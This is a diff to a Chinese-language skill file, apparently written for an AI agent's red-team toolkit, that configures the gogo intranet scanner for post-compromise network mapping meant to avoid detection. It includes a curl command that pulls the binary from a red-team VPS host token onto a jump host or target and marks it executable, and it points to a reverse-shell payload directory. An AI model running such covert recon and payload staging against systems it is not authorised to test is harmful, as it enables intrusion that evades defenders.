@@ -3,8 +3,16 @@ name: gogo-intranet
 description: gogo v2.15.0 高性能内网扫描引擎：智能/超智能模式、主动+被动指纹、关键信息提取（title/cert/JWT/邮箱/身份证）、nuclei 模板 POC、发包可控低噪声
 whenToUse: 进入内网后对大网段（/16 /12）快速测绘、要指纹与关键信息、需要尽量少发包不被发现
 role: internal
+phase: post
 enabled: true
+caps: [gogo.scan]
+asserts:
+  - bin: gogo
 ---
+
+> **路径写法（v2）**：本机工具一律写 `{{bin:名字}}`，目录写 `{{dir:名字}}`，由 runner 从
+> `config.json` 解析；外置机（VPS/目标）的地址写 `{{REDTEAM_VPS_HOST}}` 这类令牌，由 `config.env` 注入。
+> 目标机上执行的路径（`/bin/sh`、`/etc/passwd`）保持原样，并在该行注明 `[target]`。
 
 # gogo（内网测绘与指纹引擎）
 
@@ -27,12 +35,12 @@ enabled: true
 本机 : $DSH_HOME/redteam/toolkit/gogo/gogo                （v2.15.0，4.3MB，自带 3138 条指纹）
        $DSH_HOME/redteam/toolkit/gogo/gogo_windows_amd64.exe
        $DSH_HOME/redteam/toolkit/gogo/gogo_linux_arm64
-VPS  : http://<你的VPS_IP>:9100/gogo                          （技能 vps-reverse-shell 的载荷目录）
+VPS  : http://{{REDTEAM_VPS_HOST}}:9100/gogo                          （技能 vps-reverse-shell 的载荷目录）
 文档 : https://chainreactors.github.io/wiki/gogo/
 模板 : https://github.com/chainreactors/templates
 
 # 跳到跳板机/目标上执行
-curl -o gogo http://<你的VPS_IP>:9100/gogo && chmod +x gogo
+curl -o gogo http://{{REDTEAM_VPS_HOST}}:9100/gogo && chmod +x gogo
 ```
 
 安装脚本不下载 gogo，需自行放到主文件路径。Windows 与 ARM 文件同样要自己补；当前平台只用上面的主文件。
